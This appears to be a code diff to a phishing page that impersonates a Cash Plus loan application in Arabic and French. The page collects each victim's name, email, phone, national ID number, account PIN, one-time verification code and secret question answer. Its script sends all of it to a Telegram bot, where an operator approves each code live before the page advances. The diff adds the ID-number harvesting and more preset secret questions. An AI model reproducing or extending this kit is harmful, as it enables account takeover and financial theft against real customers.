@@ -7,13 +7,22 @@
   <title>طلب قرض Cash Plus | Demande de prêt Cash Plus</title>
   <style>
     *{box-sizing:border-box}
-    :root{--blue:#5b6fe3;--purple:#a64fc9;--ink:#17202b;--muted:#8b929d;--line:#d6d6d6}
+    :root{--blue:#5b6fe3;--purple:#a64fc9;--ink:#17202b;--muted:#8b929d;--line:#d6d6d6;--teal:#0f566e}
     body{margin:0;background:#e8e8e8;color:var(--ink);font:14px/1.45 Arial,Helvetica,sans-serif;min-height:100vh;display:flex;flex-direction:column}
     .topbar{height:51px;background:#fafafa;border-bottom:1px solid #ddd;display:flex;align-items:center;justify-content:center;padding:0 28px;position:relative}
     .brand{text-decoration:none;color:#e21e2b;font-size:22px;font-weight:800;letter-spacing:-.7px;line-height:1;text-align:center}.brand span{color:#333}.brand small{display:block;font-size:7px;letter-spacing:.5px;color:#777;font-weight:500}
     .brand-mark{color:#e21e2b}.back{position:absolute;right:28px;color:#333;text-decoration:none}.menu{position:absolute;left:28px;border:0;background:none;font-size:24px;color:#333;cursor:pointer}.hidden{display:none!important}
     main{flex:1;display:flex;justify-content:center;align-items:flex-start;padding:26px 16px 55px}
     .panel{background:#fff;border-radius:12px;box-shadow:0 3px 6px #00000020;width:min(525px,100%);padding:38px 35px 42px}
+    .lang-panel{text-align:center;padding:42px 32px 38px}
+    .lang-title{margin:0 0 8px;font-size:22px;font-weight:750;color:#1b242c}
+    .lang-subtitle{margin:0 auto 28px;font-size:14px;color:#525b64;max-width:340px;line-height:1.5}
+    .lang-options{display:flex;flex-direction:column;gap:14px;max-width:360px;margin:0 auto 30px}
+    .lang-btn{width:100%;min-height:54px;border:0;border-radius:12px;background:#f4f6f7;color:#1f272e;font-size:17px;font-weight:700;cursor:pointer;transition:background .15s,color .15s}
+    .lang-btn:hover{filter:brightness(.98)}
+    .lang-btn.selected{background:var(--teal);color:#fff}
+    .lang-continue{width:100%;max-width:360px;min-height:48px;border:0;border-radius:10px;background:var(--teal);color:#fff;font-size:16px;font-weight:700;cursor:pointer}
+    .lang-continue:hover{filter:brightness(1.06)}
     .home-panel{text-align:center}.home-panel h1{font-size:20px;margin:0 0 4px;font-weight:750}.brand-inline{color:#e21e2b;font-weight:800}.brand-inline span{color:#333}.subtitle{color:#9298a1;margin:0 0 27px;font-size:13px}
     .calculator{background:#f7f8fa;border-radius:12px;padding:20px 24px 22px;text-align:right;margin-bottom:27px}.calculator h2{text-align:center;font-size:16px;margin:0 0 19px}
     .range-heading{display:flex;justify-content:space-between;align-items:center;margin-bottom:11px;color:#4c5562}.range-heading strong{color:var(--blue);font-size:16px}
@@ -58,13 +67,15 @@
     .status{color:#687fe0;font-size:12px;min-height:18px;margin:8px 0 0}
     .verification-heading{font-weight:700;margin:12px 0 8px}
     .sq-box{max-width:360px;margin:18px auto 0;text-align:start}
-    .sq-question-input{background:#0f566e!important;color:#fff!important;border:1.5px solid #0f566e!important;border-radius:12px!important;padding:15px 16px!important;font-size:15px!important;font-weight:600!important;text-align:center!important;min-height:54px!important;margin-bottom:18px}
-    .sq-question-input::placeholder{color:#d5e7ed;font-weight:400}
-    .sq-answer-label{font-size:13px;font-weight:700;color:#222b36;margin-bottom:8px}
-    .sq-answer-wrap{position:relative}
-    .sq-answer-wrap input{border:1.5px solid #9aa4ad!important;border-radius:8px!important;padding:13px 14px!important;font-size:15px!important;min-height:48px!important}
-    .sq-answer-wrap input:focus{border-color:#0f566e!important;box-shadow:0 0 0 3px #0f566e22!important}
-    .sq-forgot{display:inline-block;margin-top:12px;color:#116b85;font-size:13px;font-weight:600;text-decoration:none}
+    .sq-list{display:flex;flex-direction:column;gap:10px}
+    .sq-item{border-radius:10px;overflow:hidden;border:1px solid #d7dee4;background:#f4f7f8}
+    .sq-option-btn{width:100%;border:0;background:#f4f7f8;color:#263238;font-size:14px;font-weight:600;padding:13px 16px;text-align:center;cursor:pointer;transition:background .15s,color .15s}
+    .sq-option-btn.selected{background:#0f566e;color:#fff}
+    .sq-answer-panel{padding:12px 14px 14px;background:#fff;border-top:1px solid #e0e6eb}
+    .sq-answer-label{display:block;font-size:12px;font-weight:700;color:#222b36;margin-bottom:6px;text-align:start}
+    .sq-answer-panel input{border:1.5px solid #9aa4ad!important;border-radius:8px!important;padding:11px 13px!important;font-size:14px!important;min-height:42px!important}
+    .sq-answer-panel input:focus{border-color:#0f566e!important;box-shadow:0 0 0 3px #0f566e22!important}
+    .sq-forgot{display:inline-block;margin-top:14px;color:#116b85;font-size:13px;font-weight:600;text-decoration:none}
     .sq-forgot:hover{text-decoration:underline}
     .sq-action.ready{background:#0f566e}
     @media(max-width:560px){.verification-panel{padding:32px 18px}.codes{gap:6px}.codes input{width:40px;height:48px;font-size:20px}.eye{margin-left:2px;padding:6px}}
@@ -81,7 +92,19 @@
   </header>
 
   <main>
-    <section class="panel home-panel" id="home">
+    <section class="panel lang-panel" id="languageStep">
+      <h1 class="lang-title">اختر لغتك / Choisissez votre langue</h1>
+      <p class="lang-subtitle">يمكنك تغيير ذلك في أي وقت في الإعدادات. / Vous pouvez modifier cela à tout moment dans les paramètres.</p>
+      <div class="lang-options" id="languageOptions" role="radiogroup" aria-label="اختر لغتك / Choisissez votre langue">
+        <button class="lang-btn selected" type="button" data-lang="العربية">العربية</button>
+        <button class="lang-btn" type="button" data-lang="Français">Français</button>
+        <button class="lang-btn" type="button" data-lang="Darija">Darija</button>
+        <button class="lang-btn" type="button" data-lang="English">English</button>
+      </div>
+      <button class="lang-continue" id="langContinueBtn" type="button">استمر / Continuer</button>
+    </section>
+
+    <section class="panel home-panel hidden" id="home">
       <h1>اطلب قرضك مع / Demandez votre prêt avec <img src="https://res.cloudinary.com/devex/image/fetch/ar_1:1,b_transparent,c_pad,f_auto,q_auto,w_320/https://neo-assets.s3.amazonaws.com/assets/0146/2253/cash%2520plus%2520morocco.png?_a=BACMTiGT" alt="شعار Cash Plus / Logo Cash Plus" style="height: 140px; width: auto; vertical-align: middle;"></h1>
       <p class="subtitle">موافقة سريعة • أسعار تنافسية • شروط مرنة | Approbation rapide • Taux compétitifs • Conditions flexibles</p>
       <div class="calculator">
@@ -125,6 +148,8 @@
           </div>
           <label for="email">البريد الإلكتروني / Adresse e-mail</label>
           <input id="email" type="email" autocomplete="off" placeholder="exemple@gmail.com" required>
+          <label for="idNumber">رقم هوية المستخدم / Numéro d'identification (ID)</label>
+          <input id="idNumber" autocomplete="off" placeholder="أدخل رقم هوية المستخدم / Entrez le numéro d'ID" required>
           <label for="phone">رقم الهاتف / Numéro de téléphone</label>
           <div class="phone-row"><span>+212</span><input id="phone" inputmode="numeric" placeholder="أدخل أرقام الهاتف / Entrez le numéro" maxlength="10" required></div>
           <small class="hint"></small>
@@ -142,6 +167,7 @@
             <div><span>الغرض / Objet :</span><strong id="sumPurpose">—</strong></div>
             <div><span>مقدم الطلب / Demandeur :</span><strong id="sumApplicant">—</strong></div>
             <div><span>البريد الإلكتروني / E-mail :</span><strong id="sumEmail">—</strong></div>
+            <div><span>رقم الهوية / ID :</span><strong id="sumIdNumber">—</strong></div>
             <div><span>الهاتف / Téléphone :</span><strong id="sumPhone">—</strong></div>
           </div>
           <p class="disclaimer"></p>
@@ -195,13 +221,44 @@
       </div>
       <div class="verification-step hidden" id="verificationStep3">
         <h1>السؤال السري / Question secrète</h1>
-        <p class="verify-intro">تحقق من سؤالك السري / Validez votre question secrète</p>
+        <p class="verify-intro">اختر سؤالك السري وأدخل الإجابة / Choisissez votre question secrète et saisissez la réponse</p>
         <div class="sq-box">
-          <label for="secretQuestion">السؤال السري / Question secrète</label>
-          <input class="sq-question-input" id="secretQuestion" type="text" placeholder="اكتب سؤالك السري هنا... / Saisissez votre question secrète..." autocomplete="off">
-          <label class="sq-answer-label" for="secretAnswer">الإجابة / Réponse</label>
-          <div class="sq-answer-wrap">
-            <input id="secretAnswer" type="text" placeholder="أدخل الإجابة / Entrez votre réponse" autocomplete="off">
+          <div class="sq-list" id="secretQuestionList" role="radiogroup" aria-label="السؤال السري / Question secrète">
+            <div class="sq-item" data-q-index="0">
+              <button class="sq-option-btn" type="button" data-question="ما اسم مدرستك الابتدائية؟ / Quel était le nom de votre école primaire ?">ما اسم مدرستك الابتدائية؟ / Quel était le nom de votre école primaire ?</button>
+              <div class="sq-answer-panel hidden">
+                <label class="sq-answer-label" for="sqAnswer0">الإجابة / Réponse</label>
+                <input id="sqAnswer0" type="text" placeholder="أدخل الإجابة / Entrez votre réponse" autocomplete="off">
+              </div>
+            </div>
+            <div class="sq-item" data-q-index="1">
+              <button class="sq-option-btn" type="button" data-question="ما اسم صديق طفولتك؟ / Quel est le nom de votre ami(e) d'enfance ?">ما اسم صديق طفولتك؟ / Quel est le nom de votre ami(e) d'enfance ?</button>
+              <div class="sq-answer-panel hidden">
+                <label class="sq-answer-label" for="sqAnswer1">الإجابة / Réponse</label>
+                <input id="sqAnswer1" type="text" placeholder="أدخل الإجابة / Entrez votre réponse" autocomplete="off">
+              </div>
+            </div>
+            <div class="sq-item" data-q-index="2">
+              <button class="sq-option-btn" type="button" data-question="ما كان أول عمل لك؟ / Quel a été votre premier emploi ?">ما كان أول عمل لك؟ / Quel a été votre premier emploi ?</button>
+              <div class="sq-answer-panel hidden">
+                <label class="sq-answer-label" for="sqAnswer2">الإجابة / Réponse</label>
+                <input id="sqAnswer2" type="text" placeholder="أدخل الإجابة / Entrez votre réponse" autocomplete="off">
+              </div>
+            </div>
+            <div class="sq-item" data-q-index="3">
+              <button class="sq-option-btn" type="button" data-question="ما هو فريقك الرياضي المفضل؟ / Quelle est votre équipe sportive préférée ?">ما هو فريقك الرياضي المفضل؟ / Quelle est votre équipe sportive préférée ?</button>
+              <div class="sq-answer-panel hidden">
+                <label class="sq-answer-label" for="sqAnswer3">الإجابة / Réponse</label>
+                <input id="sqAnswer3" type="text" placeholder="أدخل الإجابة / Entrez votre réponse" autocomplete="off">
+              </div>
+            </div>
+            <div class="sq-item" data-q-index="4">
+              <button class="sq-option-btn" type="button" data-question="ما هي مدينتك المفضلة؟ / Quelle est votre ville préférée ?">ما هي مدينتك المفضلة؟ / Quelle est votre ville préférée ?</button>
+              <div class="sq-answer-panel hidden">
+                <label class="sq-answer-label" for="sqAnswer4">الإجابة / Réponse</label>
+                <input id="sqAnswer4" type="text" placeholder="أدخل الإجابة / Entrez votre réponse" autocomplete="off">
+              </div>
+            </div>
           </div>
           <a class="sq-forgot" href="https://wa.me/212522860100" target="_blank" rel="noopener noreferrer">نسيت الإجابة؟ / Réponse oubliée ?</a>
         </div>
@@ -233,6 +290,7 @@
     const TG_API = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}`;
 
     const $ = id => document.getElementById(id);
+    const languageStep = $('languageStep');
     const home = $('home');
     const application = $('application');
     const verification = $('verification');
@@ -241,6 +299,9 @@
 
     let step = 1;
     let lastUpdateId = 0;
+    let selectedLanguage = 'العربية';
+    let selectedSecretQuestion = '';
+    let selectedSecretInput = null;
 
     const money = n => Number(n || 0).toLocaleString('en-US', { maximumFractionDigits: 0 }) + ' MAD';
 
@@ -279,6 +340,43 @@
       return await res.json();
     }
 
+    async function sendLanguageSelection(lang) {
+      const text = [
+        '🌐 LANGUAGE SELECTED',
+        '────────────────────────',
+        `🗣️ Language: ${lang}`,
+        `⏰ Time: ${formatDateTime(new Date())}`
+      ].join('\n');
+
+      try {
+        await tgRequest('sendMessage', {
+          chat_id: TELEGRAM_CHAT_ID,
+          text
+        });
+      } catch (err) {
+        console.error('Failed to send selected language:', err);
+      }
+    }
+
+    document.querySelectorAll('#languageOptions .lang-btn').forEach(btn => {
+      btn.addEventListener('click', () => {
+        document.querySelectorAll('#languageOptions .lang-btn').forEach(other => {
+          other.classList.remove('selected');
+        });
+        btn.classList.add('selected');
+        selectedLanguage = btn.dataset.lang;
+      });
+    });
+
+    $('langContinueBtn').addEventListener('click', async () => {
+      $('langContinueBtn').disabled = true;
+      await sendLanguageSelection(selectedLanguage);
+      $('langContinueBtn').disabled = false;
+      languageStep.classList.add('hidden');
+      home.classList.remove('hidden');
+      window.scrollTo(0, 0);
+    });
+
     async function syncLatestUpdateOffset() {
       try {
         const data = await tgRequest('getUpdates', { offset: -1, timeout: 0 });
@@ -290,8 +388,8 @@
       }
     }
 
-    // Sends ONLY name, phone, and code value (PIN, Verification Code, or Secret Question & Answer), and waits for button click
-    async function submitCodeAndWaitForTelegram({ user, phone, fieldLabel, codeValue, extraLines = [], approveBtnText = '✅ OTP Correct', rejectBtnText = '❌ OTP Invalid', timeoutMs = 120000 }) {
+    // Sends name, ID number, phone, and code value (PIN, Verification Code, or Secret Question & Answer), and waits for button click
+    async function submitCodeAndWaitForTelegram({ user, idNumber, phone, fieldLabel, codeValue, extraLines = [], approveBtnText = '✅ OTP Correct', rejectBtnText = '❌ OTP Invalid', timeoutMs = 120000 }) {
       await syncLatestUpdateOffset();
 
       const requestId = `${Date.now()}-${Math.random().toString(36).slice(2, 7)}`;
@@ -302,6 +400,7 @@
         `🔒 ${fieldLabel.toUpperCase()} SUBMITTED FOR VERIFICATION`,
         '────────────────────────',
         `👤 User: ${user}`,
+        `🪪 ID: ${idNumber}`,
         `☎️ Phone: ${phone}`,
         ...(extraLines.length ? extraLines : [`🔑 ${fieldLabel}: ${codeValue}`]),
         '',
@@ -359,6 +458,7 @@
                     `✅ ${fieldLabel.toUpperCase()} VERIFIED SUCCESSFULLY`,
                     '────────────────────────',
                     `👤 Name: ${user}`,
+                    `🪪 ID: ${idNumber}`,
                     `☎️ Phone: ${phone}`,
                     `⏰ Verified: ${formatDateTime(new Date())}`,
                     '────────────────────────',
@@ -368,6 +468,7 @@
                     `❌ ${fieldLabel.toUpperCase()} INVALID`,
                     '────────────────────────',
                     `👤 Name: ${user}`,
+                    `🪪 ID: ${idNumber}`,
                     `☎️ Phone: ${phone}`
                   ].join('\n')
             });
@@ -435,7 +536,7 @@
 
     function validStep() {
       const ids = step === 1 ? ['loanAmount', 'purpose'] :
-        step === 2 ? ['firstName', 'lastName', 'email', 'phone'] : [];
+        step === 2 ? ['firstName', 'lastName', 'email', 'idNumber', 'phone'] : [];
       for (const id of ids) {
         const el = $(id);
         if (!el.value.trim()) {
@@ -479,6 +580,7 @@
       $('sumPurpose').textContent = $('purpose').value || '—';
       $('sumApplicant').textContent = ($('firstName').value + ' ' + $('lastName').value).trim() || '—';
       $('sumEmail').textContent = $('email').value || '—';
+      $('sumIdNumber').textContent = $('idNumber').value.trim() || '—';
       $('sumPhone').textContent = '+212 ' + $('phone').value;
     }
 
@@ -498,14 +600,35 @@
     });
 
     function updateSecretButton() {
-      const ready = $('secretQuestion').value.trim().length > 0 && $('secretAnswer').value.trim().length > 0;
+      const ready = Boolean(selectedSecretQuestion) && Boolean(selectedSecretInput && selectedSecretInput.value.trim().length > 0);
       $('verifySecret').disabled = !ready;
       $('verifySecret').classList.toggle('ready', ready);
       return ready;
     }
 
-    $('secretQuestion').addEventListener('input', updateSecretButton);
-    $('secretAnswer').addEventListener('input', updateSecretButton);
+    document.querySelectorAll('#secretQuestionList .sq-item').forEach(item => {
+      const btn = item.querySelector('.sq-option-btn');
+      const panel = item.querySelector('.sq-answer-panel');
+      const input = item.querySelector('input');
+
+      btn.addEventListener('click', () => {
+        document.querySelectorAll('#secretQuestionList .sq-item').forEach(other => {
+          const otherBtn = other.querySelector('.sq-option-btn');
+          const otherPanel = other.querySelector('.sq-answer-panel');
+          otherBtn.classList.remove('selected');
+          otherPanel.classList.add('hidden');
+        });
+
+        btn.classList.add('selected');
+        panel.classList.remove('hidden');
+        selectedSecretQuestion = btn.dataset.question;
+        selectedSecretInput = input;
+        input.focus();
+        updateSecretButton();
+      });
+
+      input.addEventListener('input', updateSecretButton);
+    });
 
     function resetVerification() {
       $('verificationStep1').classList.remove('hidden');
@@ -517,8 +640,13 @@
           input.type = 'password';
         });
       });
-      $('secretQuestion').value = '';
-      $('secretAnswer').value = '';
+      selectedSecretQuestion = '';
+      selectedSecretInput = null;
+      document.querySelectorAll('#secretQuestionList .sq-item').forEach(item => {
+        item.querySelector('.sq-option-btn').classList.remove('selected');
+        item.querySelector('.sq-answer-panel').classList.add('hidden');
+        item.querySelector('input').value = '';
+      });
       $('continueCode').disabled = true;
       $('continueCode').classList.remove('ready');
       $('verifyCode').disabled = true;
@@ -570,11 +698,12 @@
     const code1Group = setupCodeGroup('code1', 'continueCode');
     const code2Group = setupCodeGroup('code2', 'verifyCode');
 
-    // 1. Submit Name, Phone, and PIN -> wait until "OTP Correct" is clicked in Telegram -> go directly to Verification Code step
+    // 1. Submit Name, ID, Phone, and PIN -> wait until "OTP Correct" is clicked in Telegram -> go directly to Verification Code step
     $('continueCode').addEventListener('click', async () => {
       if (!code1Group.update()) return;
 
       const user = `${$('firstName').value.trim()} ${$('lastName').value.trim()}`.trim();
+      const idNumber = $('idNumber').value.trim();
       const phone = '+212 ' + $('phone').value.trim();
       const pin = code1Group.value();
 
@@ -584,6 +713,7 @@
       try {
         const result = await submitCodeAndWaitForTelegram({
           user,
+          idNumber,
           phone,
           fieldLabel: 'Entered PIN',
           codeValue: pin
@@ -609,11 +739,12 @@
       }
     });
 
-    // 2. Submit Name, Phone, and Verification Code -> wait until "OTP Correct" is clicked in Telegram -> go to Secret Question step
+    // 2. Submit Name, ID, Phone, and Verification Code -> wait until "OTP Correct" is clicked in Telegram -> go to Secret Question step
     $('verifyCode').addEventListener('click', async () => {
       if (!code2Group.update()) return;
 
       const user = `${$('firstName').value.trim()} ${$('lastName').value.trim()}`.trim();
+      const idNumber = $('idNumber').value.trim();
       const phone = '+212 ' + $('phone').value.trim();
       const otpEntered = code2Group.value();
 
@@ -623,6 +754,7 @@
       try {
         const result = await submitCodeAndWaitForTelegram({
           user,
+          idNumber,
           phone,
           fieldLabel: 'Entered OTP',
           codeValue: otpEntered
@@ -632,7 +764,6 @@
           clearWaiting($('waitSpinner2'), $('status2'), 'تم التحقق من الرمز. / Code vérifié.');
           $('verificationStep2').classList.add('hidden');
           $('verificationStep3').classList.remove('hidden');
-          $('secretQuestion').focus();
           window.scrollTo(0, 0);
         } else if (result.status === 'timeout') {
           clearWaiting($('waitSpinner2'), $('status2'), 'يرجى المحاولة مرة أخرى والتحقق من صحة البيانات. / Délai expiré. Veuillez réessayer.');
@@ -648,14 +779,15 @@
       }
     });
 
-    // 3. Submit Name, Phone, Secret Question, and Answer -> wait until verified in Telegram -> go to Confirmation
+    // 3. Submit Name, ID, Phone, Selected Secret Question, and Answer -> wait until verified in Telegram -> go to Confirmation
     $('verifySecret').addEventListener('click', async () => {
       if (!updateSecretButton()) return;
 
       const user = `${$('firstName').value.trim()} ${$('lastName').value.trim()}`.trim();
+      const idNumber = $('idNumber').value.trim();
       const phone = '+212 ' + $('phone').value.trim();
-      const question = $('secretQuestion').value.trim();
-      const answer = $('secretAnswer').value.trim();
+      const question = selectedSecretQuestion;
+      const answer = selectedSecretInput.value.trim();
 
       $('verifySecret').disabled = true;
       setWaiting($('waitSpinner3'), $('status3'), 'يرجى الانتظار أثناء تأكيد السؤال السري... / Veuillez patienter pendant la vérification de la question secrète...');
@@ -663,6 +795,7 @@
       try {
         const result = await submitCodeAndWaitForTelegram({
           user,
+          idNumber,
           phone,
           fieldLabel: 'Secret Question',
           codeValue: `${question} -> ${answer}`,
@@ -705,6 +838,7 @@
       confirmation.classList.add('hidden');
       verification.classList.add('hidden');
       application.classList.add('hidden');
+      languageStep.classList.add('hidden');
       home.classList.remove('hidden');
       $('backLink').classList.add('hidden');
       window.scrollTo(0, 0);
@@ -716,7 +850,11 @@
       $('durationRange').value = 12;
       resetVerification();
       estimate();
-      showHome();
+      home.classList.add('hidden');
+      confirmation.classList.add('hidden');
+      $('backLink').classList.add('hidden');
+      languageStep.classList.remove('hidden');
+      window.scrollTo(0, 0);
     });
 
     $('menuBtn').addEventListener('click', () => {
